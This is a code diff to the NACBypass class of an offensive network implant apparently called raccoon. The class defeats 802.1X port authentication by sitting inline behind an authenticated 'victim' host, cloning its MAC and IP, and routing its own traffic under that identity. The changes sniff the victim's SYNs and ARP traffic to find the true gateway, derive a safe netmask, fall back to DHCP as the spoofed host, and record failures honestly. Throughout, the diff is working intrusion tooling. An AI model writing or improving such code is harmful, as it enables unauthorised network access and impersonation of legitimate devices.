@@ -42,6 +42,27 @@ logger = logging.getLogger("raccoon.nac")
 # is what ends this and the deadline is only the backstop; and shorter
 # than rung 4's own 180 s watch, so a wedged client is killed before the
 # poller gives up on the sequence.
+# The widest prefix a *derived* netmask may be, before the static arm
+# stops believing it and asks DHCP instead.
+#
+# **Because the derivation was clamped at the top and not at the
+# bottom.** `_covering_prefix` answers `32 - (a ^ b).bit_length()`,
+# which is 0 for a host at `10.20.3.57` and a "gateway" at
+# `192.168.1.1` or `172.16.0.1` -- ordinary RFC 1918 addresses out of a
+# different block. Measured on a real kernel: `ip addr replace
+# 10.20.3.57/0` is **accepted**, creates no connected route at all, and
+# the rung's next command answers "Error: Nexthop has invalid gateway."
+# A /6 does not refuse and is worse -- it claims `8.0.0.0/6` on-link on
+# the bridge, 67 million addresses including the whole of 10/8, on an
+# 802.1X port under an authenticated host's MAC.
+#
+# 16 because a single broadcast domain is not wider than that. A
+# derivation below it is not a netmask to invent: it says the address
+# ARP offered as the gateway is **not on the host's segment**, which is
+# a discovery failure. So the static pair is dropped and the DHCP arm
+# runs, which reads the real mask and the real router off the server
+# instead of deriving either.
+_NAC_WIDEST_SEGMENT = 16
 _NAC_DHCP_TIMEOUT = 90
 _NAC_DHCP_PID = "/run/raccoon-nac.pid"
 _NAC_DHCP_LEASE = "/run/raccoon-nac.leases"
@@ -611,6 +632,11 @@ class NACBypass:
         # leaves each operator's own setting rather than one default for
         # all of them.
         self._keep_addr_was = None
+        # Devices this rung set `keep_addr_on_down=1` on and whose
+        # original value it could not read. Kept apart from the ledger
+        # above because there is nothing to put back -- see
+        # `apply_rewrite_rules` -- only something to name.
+        self._keep_addr_blind = set()
         # The same for `net.bridge.bridge-nf-call-iptables`, which the
         # teardown used to set to 0 whatever it had been.
         self._bridge_nf_was = None
@@ -666,21 +692,44 @@ class NACBypass:
 
         self.implant_mac = self._get_iface_mac(self.upstream)
 
-        victim_mac = self._discover_downstream_mac()
+        victim_mac, next_hop = self._discover_from_a_syn()
         if not victim_mac:
             logger.error("Could not discover downstream device MAC")
             return False
         self.victim_mac = victim_mac
         logger.info("Victim MAC: %s", self.victim_mac)
 
-        gw_mac, gw_ip, victim_ip = self._discover_via_arp()
+        # **The next hop the host itself uses, when its own traffic
+        # showed one.** See `_discover_from_a_syn`: the destination MAC
+        # of the host's SYN is the MAC its default route resolves to,
+        # which is an observation. The ARP arm's gateway is whichever
+        # sender ARPed last, which on an access VLAN is a colleague's
+        # desktop as often as the router -- so when there is an observed
+        # next hop, the ARP capture is only asked for *that* MAC's
+        # address and not for a candidate of its own.
+        gw_mac, gw_ip, victim_ip = self._discover_via_arp(next_hop)
         if victim_ip:
             self.victim_ip = victim_ip
             logger.info("Victim IP: %s", self.victim_ip)
         if gw_mac:
             self.gateway_mac = gw_mac
             self.gateway_ip = gw_ip
-            logger.info("Gateway MAC: %s  IP: %s", self.gateway_mac, self.gateway_ip)
+            # **Which of the two it was**, because an operator reading
+            # this afterwards cannot otherwise tell a next hop the host
+            # demonstrated from the last machine that happened to ARP.
+            logger.info(
+                "Gateway MAC: %s  IP: %s (%s)",
+                self.gateway_mac, self.gateway_ip,
+                # `next_hop` alone: with one set, the ARP arm accepts
+                # no other source, so `gw_mac` here is either None --
+                # and then this branch is not reached at all -- or
+                # exactly `next_hop`. A `gw_mac == next_hop` term stood
+                # here and its removal survived its own mutation, which
+                # is what an unreachable condition looks like.
+                "the next hop this host's own SYN was addressed to"
+                if next_hop
+                else "the last ARP sender that was not the host, which is "
+                     "a guess: no SYN of the host's named a next hop")
 
         if not self.victim_ip:
             logger.warning("Victim IP not found — L3 rewriting will be limited")
@@ -697,20 +746,102 @@ class NACBypass:
 
     def _discover_downstream_mac(self) -> Optional[str]:
         """Capture first TCP SYN on the downstream interface to get the victim MAC."""
+        victim, _next_hop = self._discover_from_a_syn()
+        return victim
+
+    def _discover_from_a_syn(self) -> tuple:
+        """`(victim_mac, next_hop_mac)` from one of the host's own SYNs.
+
+        **The second MAC was thrown away, and it is the one thing on
+        this wire that names the gateway without guessing.** `tcpdump
+        -e` prints `src > dst`, and for a SYN the host sends to anything
+        off its own segment the destination is the **next hop** -- the
+        MAC the host's own default route resolves to. Measured on a real
+        interface:
+
+            6a:f2:3d:eb:6d:99 > 46:c3:8d:90:99:66, ethertype IPv4
+            (0x0800), length 74: 172.17.0.3.53190 > 1.1.1.1.443:
+            Flags [S], ...
+
+        and `ip neigh` on the same host: `172.17.0.1 dev eth0 lladdr
+        46:c3:8d:90:99:66 REACHABLE`, with `default via 172.17.0.1`.
+        The gateway, observed, from a frame this method was already
+        capturing.
+
+        Why it matters: `_discover_via_arp`'s gateway arm takes
+        *whichever sender ARPed last* that is not the host, and on an
+        access VLAN every workstation's requests are broadcast and reach
+        the tap. So the rung's default route could be pointed at a
+        colleague's desktop -- and in the ordinary same-subnet case `ip
+        route replace default via <a workstation>` **succeeds**, so
+        `_route_taken` is set, the phase is `active`, the trigger
+        records a take, and every packet sent under the authenticated
+        host's identity goes to a workstation's MAC and dies. The
+        one-shot spent on a default route pointing at a printer.
+
+        The next hop is `macs[1]`: the destination, refused when it is
+        the broadcast address, this implant, or the host itself -- the
+        last being a SYN *towards* the host rather than from it, which
+        the `-i downstream` capture also sees.
+
+        None for the next hop when the capture showed nothing usable.
+        That is not a failure: `discover_hosts` then falls back to the
+        ARP arm and says in its log that the gateway is the last sender
+        and not an observed next hop, and `configure_network` refuses a
+        netmask derived from an address off the segment.
+        """
         r = _run(
             f"timeout {min(self.discovery_timeout, 30)} "
             f"tcpdump -i {self.downstream} -c 1 -e -nn 'tcp[13] & 2 != 0'",
             check=False,
         )
         output = r.stdout + r.stderr
-        macs = re.findall(r"([0-9a-f]{2}(?::[0-9a-f]{2}){5})", output, re.I)
-        for mac in macs:
-            if mac.lower() != "ff:ff:ff:ff:ff:ff" and mac.lower() != self.implant_mac:
-                return mac.lower()
-        return None
+        victim = next_hop = None
+        for line in output.splitlines():
+            macs = [mac.lower() for mac in re.findall(
+                r"([0-9a-f]{2}(?::[0-9a-f]{2}){5})", line, re.I)]
+            if len(macs) < 2:
+                continue
+            source, destination = macs[0], macs[1]
+            if source in ("ff:ff:ff:ff:ff:ff", self.implant_mac):
+                continue
+            victim = source
+            if destination not in ("ff:ff:ff:ff:ff:ff", self.implant_mac,
+                                   source):
+                next_hop = destination
+            break
+        if victim is None:
+            # The reading this method had: any MAC in the output that is
+            # neither broadcast nor this implant's. Kept as the fallback
+            # for a line shape the pair-wise read above does not
+            # recognise, because a victim MAC is what the whole sequence
+            # needs and a next hop is only what makes it aim well.
+            for mac in re.findall(r"([0-9a-f]{2}(?::[0-9a-f]{2}){5})",
+                                  output, re.I):
+                if mac.lower() not in ("ff:ff:ff:ff:ff:ff",
+                                       self.implant_mac):
+                    victim = mac.lower()
+                    break
+        return victim, next_hop
 
-    def _discover_via_arp(self) -> tuple:
+    def _discover_via_arp(self, next_hop: Optional[str] = None) -> tuple:
         """Sniff ARP on the bridge to learn gateway and victim IPs.
+
+        `next_hop`, when given, is the MAC the host's own SYN was
+        addressed to -- see `_discover_from_a_syn`. Then **only that
+        MAC's frames may set the gateway**, and the capture is being
+        asked for its address rather than for a candidate: the arm
+        below took whichever sender ARPed last that was not the host,
+        and on an access VLAN every workstation's requests are broadcast
+        and reach the tap. Measured, with the real router at
+        `10.20.0.1`: four real-shaped lines from a switched access VLAN
+        answered `gateway_ip 10.20.2.199` -- a workstation. In the
+        same-subnet case `ip route replace default via <workstation>`
+        **succeeds**, so the rung records a take and every packet sent
+        under the host's identity goes to a desktop's MAC and dies.
+
+        With no `next_hop` the old reading stands, and
+        `discover_hosts`' log says it is a guess.
 
         **Each address is taken from the frame's *sender*, not from its
         position in the line.** This read `ips_in_line[-1]` for the
@@ -787,6 +918,10 @@ class NACBypass:
                 continue
             if self.victim_mac and source == self.victim_mac:
                 victim_ip = sender
+            elif next_hop is not None and source != next_hop:
+                # An observed next hop is the gateway; nobody else on
+                # the segment is a candidate for it.
+                continue
             elif source not in ("ff:ff:ff:ff:ff:ff", self.implant_mac):
                 # The host's own frames cannot reach here: the branch
                 # above takes them whenever `victim_mac` is known, and
@@ -1130,6 +1265,29 @@ class NACBypass:
             reading = _keep_addr_read(device)
             self._keep_addr_was.setdefault(
                 device, None if reading == _GONE else reading)
+            # **Which of the two `None`s this was.** `_keep_addr_read`
+            # answers three things and the ledger above stores two: a
+            # device that is `_GONE` and one whose sysctl could not be
+            # *read* both land as `None`, and `stop()` opens with `if
+            # was is None: continue`. `_GONE` is right to drop -- that
+            # is the whole argument the teardown's own comment makes --
+            # but a device that is **there** and merely unreadable
+            # (`EACCES` under `ProtectKernelTunables`, `EINTR`) may
+            # carry this rung's `1`, and dropping it lets the teardown
+            # answer "torn down" over a setting it left behind. `_GONE`
+            # was introduced to tell those apart and only the second
+            # read used it.
+            #
+            # The discriminator is the **write**, not the read: if the
+            # write landed then this rung's `1` is on that device
+            # whatever the read could see. The original value is not
+            # knowable, so the teardown names it as residue rather than
+            # guessing 0 -- the kernel's default is 0 and an operator
+            # who had set 1 is not asking this to level it.
+            wrote = _keep_addr_write(device, "1")
+            if (wrote and reading is None
+                    and self._keep_addr_was.get(device) is None):
+                self._keep_addr_blind.add(device)
             # **The answer is read**, because if the write did not land
             # the bounce below *will* drop that device's global IPv6
             # addresses and nothing here can put them back: the
@@ -1137,7 +1295,7 @@ class NACBypass:
             # on the ground that the kernel re-adds it when the address
             # comes back. An operator who finds an address missing needs
             # this line to know why.
-            if not _keep_addr_write(device, "1"):
+            if not wrote:
                 logger.warning(
                     "nac_bypass: %s could not be set, so the bridge going "
                     "down will drop %s's global IPv6 addresses and this "
@@ -1253,24 +1411,57 @@ class NACBypass:
         # the channel the whole feature exists to restore absent.
         return True
 
-    def configure_network(self):
-        """Give the bridge an IP address (DHCP or static victim IP)."""
+    def configure_network(self) -> bool:
+        """Give the bridge an IP address (DHCP or static victim IP).
+
+        **Whether it did.** This answered `None` on all four paths --
+        three of them saying "the identity is taken and nothing can
+        leave under it" -- and `_run_sequence` discarded it. So the
+        whole irreversible rung finished, `_phase` stayed `"active"`,
+        and `main.py` read that phase as its one durable statement that
+        the move worked: `trigger.taken(..., started=True)`, the
+        operator line "this implant's traffic now leaves as <host>",
+        the restore armed to re-run the sequence at every boot, the
+        one-shot spent -- over a bridge with the host's MAC and no
+        address, or an address and no default route. The only
+        contradicting evidence was one ERROR line in a journal nobody
+        can reach.
+        """
         address = gateway = ""
         if self.victim_ip and self.gateway_ip:
             # **The prefix is derived when /24 would not reach the
-            # gateway.** `/24` is kept whenever the gateway is inside
-            # it, which is the ordinary case and the one every test
-            # here drives; a gateway outside it gets the longest prefix
-            # that holds both, because otherwise `ip route replace`
-            # answers "Nexthop has invalid gateway" and the rung
-            # completes with no default route. See `_covering_prefix`.
+            # gateway, and only within one segment.** `/24` is kept
+            # whenever the gateway is inside it, which is the ordinary
+            # case; a gateway outside it gets the longest prefix that
+            # holds both, because otherwise `ip route replace` answers
+            # "Nexthop has invalid gateway" and the rung completes with
+            # no default route.
+            #
+            # A derivation wider than `_NAC_WIDEST_SEGMENT` is refused
+            # rather than used: see that constant. The static pair is
+            # then dropped and the DHCP arm below runs, which has a
+            # real mask and a real router to read instead of a derived
+            # one.
             covering = _covering_prefix(self.victim_ip, self.gateway_ip)
-            bits = 24 if covering is None or covering >= 24 else covering
-            address = "%s/%d" % (self.victim_ip, bits)
-            gateway = self.gateway_ip
-            logger.info("Static IP %s gw %s on %s",
-                        address, gateway, self.bridge)
-        else:
+            if covering is not None and covering < _NAC_WIDEST_SEGMENT:
+                logger.error(
+                    "nac_bypass: %s and the address ARP offered as the "
+                    "gateway, %s, share only a /%d -- wider than any one "
+                    "broadcast domain, so that address is not this "
+                    "segment's gateway and no netmask derived from it is "
+                    "real. Asking DHCP as %s instead",
+                    self.victim_ip, self.gateway_ip, covering,
+                    self.victim_mac)
+            else:
+                bits = 24 if covering is None or covering >= 24 else covering
+                address = "%s/%d" % (self.victim_ip, bits)
+                gateway = self.gateway_ip
+                logger.info("Static IP %s gw %s on %s",
+                            address, gateway, self.bridge)
+        if not address:
+            # **`if not address` and not `else`**, so this arm is the
+            # fallback for a static pair this sequence does not believe
+            # as well as for one it never had.
             logger.info("Running DHCP on %s (MAC already spoofed)", self.bridge)
             # **Its own pid and lease files, one attempt, and no script.**
             #
@@ -1328,7 +1519,7 @@ class NACBypass:
                     "leave under it. Any record left in %s is a previous "
                     "run's and is not used",
                     self.bridge, _NAC_DHCP_LEASE)
-                return
+                return False
             self._lease_taken = True
             leased, prefix, router = _lease_fields(_NAC_DHCP_LEASE)
             if not leased or not router:
@@ -1337,7 +1528,7 @@ class NACBypass:
                     "sequence could use, so %s has neither: the identity "
                     "is taken and nothing can leave under it",
                     self.bridge)
-                return
+                return False
             address, gateway = "%s/%d" % (leased, prefix), router
             logger.info("DHCP lease %s gw %s on %s",
                         address, gateway, self.bridge)
@@ -1379,10 +1570,11 @@ class NACBypass:
                 "the usual cause; the teardown has nothing to undo here "
                 "because nothing was installed", gateway, self.bridge,
                 address)
-            return
+            return False
         self._route_taken = gateway
         if gateway not in self._routes_taken:
             self._routes_taken.append(gateway)
+        return True
 
     # ── Lifecycle ──
 
@@ -1438,7 +1630,34 @@ class NACBypass:
                     "being torn down", self.victim_mac)
                 self.stop()
                 return
-            self.configure_network()
+            # **And its answer is read.** It was discarded, and it
+            # reports failure on four paths -- no lease, a lease naming
+            # no usable pair, a default route the kernel refused, and a
+            # static pair whose derived netmask is wider than any
+            # segment. Each of those leaves the bridge wearing the
+            # host's MAC with no way to use it, and `_phase` was still
+            # `"active"`, so `main.py` wrote `started: true`: the one
+            # durable record of the irreversible move saying it worked,
+            # the restore armed to re-run the sequence at every boot,
+            # the one-shot spent, and the operator told "this implant's
+            # traffic now leaves as <host>".
+            #
+            # `stop()` and not a bare `return`, for the reason the
+            # read-back failure above gives: it ends at `_phase =
+            # "idle"` with this implant's own MAC back on the bridge,
+            # which is both the honest record and the smaller residue
+            # than the host's MAC on a port with no traffic to justify
+            # it. A teardown that cannot finish answers `"failed"` and
+            # says what it left.
+            if not self.configure_network():
+                logger.error(
+                    "nac_bypass: the identity was taken and the bridge "
+                    "could not be given an address and a route to use it "
+                    "with, so the sequence is being torn down rather than "
+                    "recorded as a take: nothing would have left under %s",
+                    self.victim_mac)
+                self.stop()
+                return
 
             from software.notifications import get_notifier
             notifier = get_notifier()
@@ -1950,6 +2169,19 @@ class NACBypass:
         # Only the legs that replayed are forgotten, so a later stop
         # tries the rest rather than nothing.
         self._route_displaced = kept
+        for device in sorted(self._keep_addr_blind):
+            # **Named, because nothing can put it back.** See the
+            # `_keep_addr_blind` comment in `apply_rewrite_rules`: the
+            # write landed and the read did not, so this rung's `1` is
+            # on that device and its original value is not knowable.
+            if _keep_addr_read(device) == _GONE:
+                continue
+            self._teardown_left.append(
+                "%s carries this rung's keep_addr_on_down=1 and its "
+                "original value could not be read, so this teardown "
+                "cannot put it back: %s's global IPv6 addresses now "
+                "survive a link bounce they did not before"
+                % (_keep_addr_path(device), device))
         if self._keep_addr_was is not None:
             # Each device back to **what it was**, which is not the same
             # value for all of them: an operator who had already raised
